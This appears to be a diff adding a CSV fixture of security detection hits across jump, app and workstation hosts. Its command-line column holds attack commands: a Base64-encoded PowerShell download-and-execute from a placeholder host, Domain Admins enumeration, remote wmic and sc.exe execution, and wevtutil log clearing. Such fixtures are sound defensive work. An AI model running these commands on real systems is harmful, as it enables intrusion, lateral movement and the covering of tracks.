@@ -1,0 +1,7 @@
+hit_id,time,contributor,dest,user,risk_score,detail,parent_process_name,process
+SD1:srv-jump-01:adm-mhale:20261121T080315Z,2026-11-21T08:03:15Z,SD1,srv-jump-01,adm-mhale,30,downgrade=0; parent_hosts=0,explorer.exe,powershell.exe -nop -w hidden -enc RwBlAHQALQBBAEQARwByAG8AdQBwAE0AZQBtAGIAZQByACAAJwBEAG8AbQBhAGkAbgAgAEEAZABtAGkAbgBzACcAIAB8ACAAUwBlAGwAZQBjAHQALQBPAGIAagBlAGMAdAAgAFMAYQBtAEEAYwBjAG8AdQBuAHQATgBhAG0AZQA=
+SD2:srv-jump-01:adm-mhale:20261121T080640Z,2026-11-21T08:06:40Z,SD2,srv-jump-01,adm-mhale,40,target=srv-fs-01; peer=0,powershell.exe,"wmic /node:srv-fs-01 process call create ""cmd.exe /c rundll32.exe C:\ProgramData\vmtools.dll,Start"""
+SD4:wks-rn-0744:rahul.nair:20261121T121002Z,2026-11-21T12:10:02Z,SD4,wks-rn-0744,rahul.nair,10,log=application,code.exe,wevtutil.exe cl Application
+SD3:srv-app-01:adm-rmenon:20261121T153620Z,2026-11-21T15:36:20Z,SD3,srv-app-01,adm-rmenon,40,target=srv-sql-01; svc_name=winsvcupd; svc_hosts=0,cmd.exe,"sc.exe \\srv-sql-01 create WinSvcUpd binPath= ""C:\Windows\Temp\svcupd.exe"" start= auto"
+SD4:srv-app-01:adm-rmenon:20261121T154105Z,2026-11-21T15:41:05Z,SD4,srv-app-01,adm-rmenon,50,log=security,cmd.exe,wevtutil.exe cl Security
+SD1:wks-de-3011:anja.lowe:20261121T210210Z,2026-11-21T21:02:10Z,SD1,wks-de-3011,anja.lowe,60,downgrade=1; parent_hosts=0,explorer.exe,powershell.exe -version 2 -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHMAeQBuAGMALgBlAHgAYQBtAHAAbABlAC8AdQAuAHAAcwAxACcAKQA=
